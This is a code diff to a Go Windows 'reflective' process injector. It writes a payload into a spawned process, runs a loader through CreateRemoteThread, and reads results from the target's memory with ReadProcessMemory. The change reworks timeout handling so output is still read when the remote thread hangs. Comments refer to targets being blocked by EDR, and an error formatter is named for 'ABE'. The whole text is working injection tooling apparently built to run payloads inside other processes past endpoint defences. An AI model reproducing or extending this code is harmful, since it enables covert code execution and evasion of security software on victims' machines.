@@ -4,6 +4,7 @@ package injector
 
 import (
 	"encoding/binary"
+	"errors"
 	"fmt"
 	"os"
 	"runtime"
@@ -63,7 +64,7 @@ func (r *Reflective) Inject(exePath string, payload []byte, env map[string]strin
 		}
 	}()
 
-	remoteBase, err := writeRemotePayload(pi.Process, payload)
+	payloadBase, err := writeRemotePayload(pi.Process, payload)
 	if err != nil {
 		return nil, err
 	}
@@ -76,17 +77,24 @@ func (r *Reflective) Inject(exePath string, payload []byte, env map[string]strin
 		return nil, err
 	}
 
-	if err := runAndWait(pi.Process, remoteBase, loaderRVA, paramsBase, r.wait()); err != nil {
-		return nil, err
+	waitErr := runAndWait(pi.Process, payloadBase, loaderRVA, paramsBase, r.wait())
+	if waitErr != nil && !errors.Is(waitErr, errBootstrapTimeout) {
+		return nil, waitErr
 	}
 
-	// Read output before TerminateProcess — after kill the memory is gone.
+	// The process is still alive here, whether the thread finished or hung, so read scratch before the kill frees it.
 	result, readErr := readScratch(pi.Process, scratchBase)
 
 	_ = windows.TerminateProcess(pi.Process, 0)
 	_, _ = windows.WaitForSingleObject(pi.Process, uint32(terminateWait/time.Millisecond))
 	terminated = true
 
+	if waitErr != nil {
+		if readErr != nil {
+			return nil, fmt.Errorf("%w (scratch unreadable: %w)", waitErr, readErr)
+		}
+		return nil, fmt.Errorf("%w (%s)", waitErr, formatABEError(result))
+	}
 	if readErr != nil {
 		return nil, fmt.Errorf("injector: %w", readErr)
 	}
@@ -254,9 +262,12 @@ func writeBootstrapParams(proc windows.Handle, scratchBase uintptr) (uintptr, er
 // stillActive is STILL_ACTIVE, the exit code GetExitCodeProcess reports for a process that is still running.
 const stillActive uint32 = 259
 
-func runAndWait(proc windows.Handle, remoteBase uintptr, loaderRVA uint32, param uintptr, wait time.Duration) error {
-	entry := remoteBase + uintptr(loaderRVA)
-	hThread, err := winapi.CreateRemoteThread(proc, entry, param)
+// errBootstrapTimeout marks a WAIT_TIMEOUT so Inject reads the progress marker before the process is killed.
+var errBootstrapTimeout = errors.New("injector: remote Bootstrap thread timed out")
+
+func runAndWait(proc windows.Handle, payloadBase uintptr, loaderRVA uint32, paramsBase uintptr, wait time.Duration) error {
+	entry := payloadBase + uintptr(loaderRVA)
+	hThread, err := winapi.CreateRemoteThread(proc, entry, paramsBase)
 	if err != nil {
 		// A dead target and an EDR-blocked live one need different fixes, so the error says which it was.
 		var exitCode uint32
@@ -278,17 +289,17 @@ func runAndWait(proc windows.Handle, remoteBase uintptr, loaderRVA uint32, param
 	case windows.WAIT_OBJECT_0:
 		return nil
 	case uint32(windows.WAIT_TIMEOUT):
-		return fmt.Errorf("injector: remote Bootstrap thread timed out after %s", wait)
+		return fmt.Errorf("%w after %s", errBootstrapTimeout, wait)
 	default:
 		return fmt.Errorf("injector: remote Bootstrap thread wait returned 0x%x", state)
 	}
 }
 
 // readScratch errs only when our own read fails; a failure the payload reports comes back in the result.
-func readScratch(proc windows.Handle, remoteBase uintptr) (scratchResult, error) {
+func readScratch(proc windows.Handle, scratchBase uintptr) (scratchResult, error) {
 	buf := make([]byte, bootstrap.ScratchSize)
 	var n uintptr
-	if err := windows.ReadProcessMemory(proc, remoteBase, &buf[0], uintptr(len(buf)), &n); err != nil {
+	if err := windows.ReadProcessMemory(proc, scratchBase, &buf[0], uintptr(len(buf)), &n); err != nil {
 		return scratchResult{}, fmt.Errorf("read scratch: %w", err)
 	}
 	if int(n) != len(buf) {
